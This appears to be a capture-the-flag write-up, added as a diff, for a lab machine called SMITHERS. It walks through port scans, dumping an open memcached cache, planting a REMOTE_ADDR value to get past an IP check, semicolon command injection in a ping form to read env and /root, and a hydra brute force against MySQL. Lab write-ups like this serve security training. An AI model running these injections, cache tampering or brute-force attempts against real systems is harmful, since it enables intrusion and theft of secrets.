@@ -1,0 +1,70 @@
+SMITHERS 7 flags (5:others, env, root) ip: 10.0.1.1
+
+I use nmap to scan the ip:
+$ sudo nmap -sS -p- -T4 10.0.1.1
+[sudo] password for darkglitch: 
+Starting Nmap 7.993 ( https://nmap.org ) at 2026-12-05 15:13 +0800
+Nmap scan report for 10.0.1.1
+Host is up (0.28s latency).
+Not shown: 65533 closed tcp ports (reset)
+PORT      STATE SERVICE
+10888/tcp open  unknown
+11211/tcp open  memcache
+
+
+I use telnet to connect to the memecache
+$ telnet 10.0.1.1 11211
+#Successfully connected or you can use nc
+$ nc -v 10.0.1.1 11211
+#Successfully connected
+
+so I dump a cached in metadata using this:
+$ lru_crawler metadump all
+#so I get the key=ETSCTF
+
+get the key using command in memcached
+$ get ETSCTF
+#ETSCTF_8a2c2104e528d3183669477f6a367105
+
+Go back to the telnet again and type some command base on the exposed ip in web in port 10888
+$ telnet 10.0.1.1 11211
+Trying 10.0.1.1...
+Connected to 10.0.1.1.
+Escape character is '^]'.
+add REMOTE_ADDR 0 0 10		# Add this
+10.10.0.19			# And also this after that quit and go to the web and refresh it so you can see the 2 flag
+STORED
+quit
+
+
+so we are in a web there is a text field to ping an ip in that so we gonna use some vuln validation separated with semicolon
+$ 127.0.0.1; id		#the output here is the same command when getting an id in device
+$ 127.0.0.1; env	#getting the flag in the .env
+$ 127.0.0.1; ls /root	#getting the flag in the root
+$ 127.0.0.1; cat * 	#reading all the file inside in files using cat *
+$ 127.0.0.1; ls /	$ reading all the files and folders in /
+
+
+
+When I search the http://10.0.1.1:10888 I see an ip address 10.10.0.19 so I scan this ip
+and there is an exposed ports I found the mysql and ssh
+$ sudo nmap -sS -p- -T4 10.10.0.19
+Starting Nmap 7.993 ( https://nmap.org ) at 2026-12-05 15:44 +0800
+Nmap scan report for 10.10.0.19
+Host is up (0.000077s latency).
+Not shown: 65533 filtered tcp ports (no-response)
+PORT     STATE SERVICE
+22/tcp   open  ssh
+3306/tcp open  mysql
+
+Trying to bruteforce the mysql but it end up to blocked connection:
+$ hydra -l root -P /usr/share/dict/rockyou.txt -t 1 -c 2 mysql://10.10.0.19   
+Hydra v9.7 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-05 15:51:56
+[WARNING] Restorefile (you have 10 seconds to abort... (use option -I to skip waiting)) from a previous session found, to prevent overwriting, ./hydra.restore
+[DATA] max 1 task per 1 server, overall 1 task, 14344401 login tries (l:1/p:14344401), ~14344401 tries per task
+[DATA] attacking mysql://10.10.0.19:3306/
+[ERROR] Host '10.10.0.19' is blocked because of many connection errors; unblock with 'mariadb-admin flush-hosts'
+[ERROR] Host '10.10.0.19' is blocked because of many connection errors; unblock with 'mariadb-admin flush-hosts'
+[ERROR] Host '10.10.0.19' is blocked because of many connection errors; unblock with 'mariadb-admin flush-hosts'
